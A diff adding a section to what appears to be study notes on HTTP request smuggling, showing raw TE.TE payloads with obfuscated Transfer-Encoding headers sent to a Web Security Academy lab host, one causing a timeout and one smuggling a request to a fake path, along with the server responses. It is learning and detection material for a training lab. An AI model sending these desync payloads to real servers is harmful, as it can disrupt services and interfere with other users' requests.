@@ -207,6 +207,79 @@ query=smuggled
 
 Since this request now contains an invalid URL, the server will respond with status code 404, indicating that the attack request did indeed interfere with it.
 
+<h2>TE.TE Identification</h2>
+
+**Timing Delay/Server Timeout**
+
+```
+POST / HTTP/1.1
+Host: 0aef00110308c685817235e300bf0023.web-security-academy.net
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 6
+Transfer-Encoding: chunked
+Transfer-Encoding: fakechunked
+
+0
+
+X
+```
+
+```
+HTTP/1.1 500 Internal Server Error
+Content-Type: text/html; charset=utf-8
+Connection: close
+Content-Length: 125
+
+<html><head><title>Server Error: Proxy error</title></head><body><h1>Server Error: Communication timed out</h1></body></html>
+```
+
+**CAUSE A DIFFERENTIAL RESPONSE**
+
+[REQUEST]
+
+```
+POST / HTTP/1.1
+Host: 0aef00110308c685817235e300bf0023.web-security-academy.net
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 4
+Transfer-Encoding: chunked
+Transfer-Encoding: fakechunked
+
+a8
+GET /fakepath69420 HTTP/1.1
+Host: 0aef00110308c685817235e300bf0023.web-security-academy.net
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 15
+
+x=1
+0
+
+```
+
+[RESPONSE 1]
+
+```
+HTTP/1.1 200 OK
+Content-Type: text/html; charset=utf-8
+Set-Cookie: session=8x3prwFvSYHmxfPqCnmfdQG2nOtOweOb; Secure; HttpOnly; SameSite=None
+X-Frame-Options: SAMEORIGIN
+Connection: close
+Content-Length: 11421
+```
+
+[RESPONSE 2]
+
+```
+HTTP/1.1 404 Not Found
+Content-Type: application/json; charset=utf-8
+Set-Cookie: session=YPwYZs36JnuTx53yWttEh30NXVAvBncb; Secure; HttpOnly; SameSite=None
+X-Frame-Options: SAMEORIGIN
+Connection: close
+Content-Length: 11
+
+"Not Found"
+```
+
 <h1>How To Identify HTTP/2 Desync Vulnerabilities - FOR EDUCATIONAL PURPOSES ONLY</h1>
 
 <h2>H2.CL</h2>
